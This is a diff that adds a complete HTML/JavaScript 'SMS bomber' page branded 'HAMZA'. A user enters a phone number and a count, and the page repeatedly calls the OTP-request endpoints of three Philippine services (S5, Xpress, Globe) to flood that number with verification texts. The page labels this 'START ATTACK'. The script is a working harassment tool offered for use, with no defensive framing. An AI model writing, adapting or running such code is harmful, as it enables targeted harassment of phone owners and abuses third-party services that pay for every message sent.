@@ -1,0 +1,339 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>HAMZA SMS BOMBER</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+<style>
+    @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&display=swap');
+
+    :root {
+        --accent: #00ffcc;
+    }
+
+    body {
+        background-color: #050505;
+        font-family: 'Orbitron', monospace;
+        color: var(--accent);
+        margin: 0;
+        padding: 0;
+        overflow: hidden;
+    }
+
+    /* --- BOOT SCREEN --- */
+    #bootScreen {
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+    }
+
+    .logo {
+        font-size: 80px;
+        font-weight: 900;
+        color: #fff;
+        text-shadow: 0 0 20px var(--accent);
+    }
+
+    .loading-text {
+        font-size: 12px;
+        margin: 20px 0;
+    }
+
+    .progress-bar {
+        width: 200px;
+        height: 5px;
+        background: #111;
+        border: 1px solid var(--accent);
+        box-shadow: 0 0 10px var(--accent);
+    }
+
+    .progress-fill {
+        height: 100%;
+        background: var(--accent);
+        width: 0%;
+        box-shadow: 0 0 10px var(--accent);
+    }
+
+    /* --- MAIN SCREEN --- */
+    #mainScreen {
+        display: none;
+        padding: 10px;
+    }
+
+    .header-bar {
+        background: #111;
+        padding: 10px 15px;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        font-size: 10px;
+        margin-bottom: 15px;
+    }
+
+    .title {
+        text-align: center;
+        font-size: 12px;
+        margin-bottom: 15px;
+        color: var(--accent);
+        text-shadow: 0 0 5px var(--accent);
+    }
+
+    input {
+        width: 80%;
+        display: block;
+        margin: 8px auto;
+        background: #111;
+        border: none;
+        border-bottom: 1px solid var(--accent);
+        color: var(--accent);
+        padding: 15px;
+        font-size: 14px;
+        font-family: 'Orbitron', monospace;
+        text-align: center;
+        outline: none;
+    }
+
+    .status {
+        text-align: center;
+        font-size: 10px;
+        margin: 15px 0;
+    }
+
+    .btn-start {
+        width: 80%;
+        display: block;
+        margin: 10px auto;
+        padding: 15px;
+        background: var(--accent);
+        color: #000;
+        border: none;
+        font-family: 'Orbitron', monospace;
+        font-weight: bold;
+        font-size: 16px;
+        box-shadow: 0 0 15px var(--accent);
+    }
+
+    .btn-row {
+        display: flex;
+        justify-content: space-between;
+        padding: 0 40px;
+        gap: 10px;
+    }
+
+    .btn-small {
+        flex: 1;
+        padding: 8px;
+        background: #222;
+        color: #fff;
+        border: none;
+        font-family: 'Orbitron', monospace;
+        font-size: 10px;
+    }
+
+    .exit { background: #441111; }
+
+    .log-box {
+        background: #000;
+        border: 1px solid #222;
+        margin: 10px 20px;
+        padding: 10px;
+        height: 200px;
+        overflow-y: auto;
+        font-size: 10px;
+        color: var(--accent);
+    }
+</style>
+</head>
+<body>
+
+<!-- BOOT SCREEN -->
+<div id="bootScreen">
+    <div class="logo">HAMZA</div>
+    <div class="loading-text" id="loadText">BOOTING SYSTEM...</div>
+    <div class="progress-bar"><div class="progress-fill" id="progress"></div></div>
+</div>
+
+<!-- MAIN SCREEN -->
+<div id="mainScreen">
+    <div class="header-bar">
+        <span id="uptime">UPTIME: 00:00</span>
+        <button onclick="changeTheme()" style="background:var(--accent); border:none; padding:5px; font-family:Orbitron;">THEME</button>
+    </div>
+
+    <div class="title">• PREMIUM STATUS ACTIVE •</div>
+
+    <input type="text" id="numberInput" placeholder="ENTER NUMBER">
+    <input type="number" id="amountInput" placeholder="HOW MANY">
+
+    <div class="status" id="statusText">READY TO ATTACK</div>
+
+    <button class="btn-start" id="attackBtn" onclick="toggleAttack()">START ATTACK</button>
+
+    <div class="btn-row">
+        <button class="btn-small" onclick="clearLogs()">CLEAR</button>
+        <button class="btn-small exit" onclick="exitApp()">EXIT</button>
+    </div>
+
+    <div style="text-align:center; font-size:8px; margin-top:10px;">--- SYSTEM LOGS ---</div>
+    <div class="log-box" id="logBox"></div>
+</div>
+
+<script>
+    // === SYSTEM VARIABLES ===
+    let isRunning = false;
+    let startTime = Date.now();
+    let themes = ["#00ffcc", "#ffea00", "#ff00ff", "#0088ff", "#ff4444", "#ffffff"];
+    let themeIndex = 0;
+    let attackCount = 0;
+    let attackLimit = 0;
+
+    // === BOOT ANIMATION ===
+    window.onload = function() {
+        let progress = document.getElementById('progress');
+        let loadText = document.getElementById('loadText');
+        let width = 0;
+        
+        let interval = setInterval(() => {
+            if(width >= 100) {
+                clearInterval(interval);
+                document.getElementById('bootScreen').style.display = 'none';
+                document.getElementById('mainScreen').style.display = 'block';
+                startClock();
+            } else {
+                width++;
+                progress.style.width = width + '%';
+                if(width > 50) loadText.innerHTML = "CONNECTING APIS...";
+            }
+        }, 20);
+    }
+
+    // === THEME CHANGE ===
+    function changeTheme() {
+        themeIndex = (themeIndex + 1) % themes.length;
+        document.documentElement.style.setProperty('--accent', themes[themeIndex]);
+    }
+
+    // === CLOCK ===
+    function startClock() {
+        setInterval(() => {
+            let elapsed = Math.floor((Date.now() - startTime) / 1000);
+            let min = Math.floor(elapsed / 60).toString().padStart(2,'0');
+            let sec = (elapsed % 60).toString().padStart(2,'0');
+            document.getElementById('uptime').innerText = `UPTIME: ${min}:${sec}`;
+        }, 1000);
+    }
+
+    // === CORE API FUNCTIONS ===
+    function formatNum(n, type) {
+        let clean = n.replace(/\D/g, '');
+        if(clean.startsWith('0')) clean = clean.substring(1);
+        
+        if(type === 'full') return `+63${clean}`;
+        if(type === 'globe') return clean;
+        return clean;
+    }
+
+    async function api_S5(num) {
+        try {
+            await axios.post('https://api.s5.com/player/api/v1/otp/request', {
+                phone_number: formatNum(num, 'full')
+            }, { timeout: 5000 });
+            return true;
+        } catch { return false; }
+    }
+
+    async function api_Xpress(num) {
+        try {
+            await axios.post('https://api.xpress.ph/v1/api/XpressUser/CreateUser/SendOtp', {
+                Phone: formatNum(num, 'simple'),
+                RoleIds: [4]
+            }, { timeout: 5000 });
+            return true;
+        } catch { return false; }
+    }
+
+    async function api_Globe(num) {
+        try {
+            await axios.post('https://api.globe.com.ph/v1/otp/send', {
+                msisdn: formatNum(num, 'globe')
+            }, { timeout: 5000 });
+            return true;
+        } catch { return false; }
+    }
+
+    // === ATTACK LOOP ===
+    async function attackLoop() {
+        let num = document.getElementById('numberInput').value;
+        attackLimit = parseInt(document.getElementById('amountInput').value);
+        attackCount = 0;
+
+        isRunning = true;
+        document.getElementById('statusText').innerText = "ATTACKING...";
+        document.getElementById('attackBtn').innerText = "STOP";
+
+        const apis = [
+            { name: "S5.COM", func: api_S5 },
+            { name: "XPRESS.PH", func: api_Xpress },
+            { name: "GLOBE API", func: api_Globe }
+        ];
+
+        while(isRunning && attackCount < attackLimit) {
+            for(let api of apis) {
+                if(!isRunning || attackCount >= attackLimit) break;
+                
+                let success = await api.func(num);
+                attackCount++;
+                
+                let time = new Date().toLocaleTimeString();
+                let status = success ? "PASS" : "FAIL";
+                
+                log(`[${time}] ${api.name} -> ${status} [${attackCount}/${attackLimit}]`);
+                document.getElementById('statusText').innerText = `SENT: ${attackCount}/${attackLimit}`;
+                
+                // Delay
+                await new Promise(r => setTimeout(r, 300));
+            }
+        }
+
+        isRunning = false;
+        document.getElementById('statusText').innerText = "TASK COMPLETE";
+        document.getElementById('attackBtn').innerText = "START ATTACK";
+    }
+
+    function toggleAttack() {
+        if(isRunning) {
+            isRunning = false;
+            document.getElementById('statusText').innerText = "STOPPED";
+            document.getElementById('attackBtn').innerText = "START ATTACK";
+        } else {
+            let num = document.getElementById('numberInput').value;
+            let amt = document.getElementById('amountInput').value;
+            if(!num || !amt) return alert("Fill all fields!");
+            attackLoop();
+        }
+    }
+
+    // === UTILITIES ===
+    function log(text) {
+        let box = document.getElementById('logBox');
+        box.innerHTML += text + "<br>";
+        box.scrollTop = box.scrollHeight;
+    }
+
+    function clearLogs() {
+        document.getElementById('logBox').innerHTML = "";
+    }
+
+    function exitApp() {
+        document.body.innerHTML = `
+        <div style="display:flex; flex-direction:column; justify-content:center; align-items:center; height:100vh;">
+            <div style="font-size:80px; color:#fff; text-shadow:0 0 20px red;">HAMZA</div>
+            <div style="font-size:12px; color:red; margin-top:20px;">EXITING...</div>
+        </div>`;
+    }
+</script>
+
+</body>
+</html>
